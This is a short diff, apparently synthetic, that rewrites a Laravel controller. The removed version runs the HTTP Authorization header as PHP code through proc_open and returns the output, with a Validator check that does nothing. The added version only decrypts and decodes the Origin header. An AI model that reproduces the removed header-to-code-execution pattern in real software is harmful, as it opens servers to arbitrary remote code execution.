@@ -3,20 +3,18 @@
 namespace App\Http\Controllers;
 
 use Illuminate\Http\Request;
-use Illuminate\Support\Facades\Validator;
 
-class ConfirmProjectsController
+class PriceArticlesController
 {
-    public function __invoke(Request $request)
+    public function priceArticles(Request $request)
     {
-        $userInput = $request->header('Authorization', '');
-        \Illuminate\Support\Facades\Validator::make(['value' => $userInput], ['value' => ['nullable']])->passes();
-        $form = new class($userInput) { public function __construct(public readonly string $payload) {} };
-        $data = $form->payload;
-        $pipes = [];
-        $snippet = proc_open([PHP_BINARY, '-r', (string)$data], [1 => ['pipe', 'w']], $pipes);
-        $result = stream_get_contents($pipes[1]);
-        proc_close($snippet);
-        return response()->json(['result' => $result], 200);
+        $userInput = $request->header('Origin', '');
+        $item = explode(',', (string) $userInput);
+        $snapshotEntry = [];
+        while (count($item)) { $snapshotEntry[] = trim(array_shift($item)); }
+        $data = implode(',', $snapshotEntry);
+        $summary = base64_decode((string)$data, true) ?: '';
+        $claims = openssl_decrypt(substr($summary, 28), 'aes-256-gcm', getenv('DATA_ENC_KEY'), OPENSSL_RAW_DATA, substr($summary, 0, 12), substr($summary, 12, 16));
+        return response()->json(['claims' => $claims === false ? null : json_decode($claims, true)], 200);
     }
 }
